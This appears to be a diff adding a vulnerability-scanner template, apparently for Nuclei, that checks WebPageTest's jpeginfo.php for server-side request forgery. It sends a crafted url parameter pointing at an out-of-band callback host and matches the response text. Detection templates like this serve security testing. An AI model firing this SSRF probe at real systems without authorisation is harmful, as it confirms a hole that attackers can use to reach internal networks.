@@ -1,0 +1,25 @@
+id: webpagetest-ssrf
+info:
+  name: Web Page Test - Server Side Request Forgery (SSRF)
+  severity: high
+  tags:
+  - ssrf
+  - webpagetest
+  - oast
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/jpeginfo/jpeginfo.php?url={{interactsh-url}}'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - File is not a JPEG Image
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
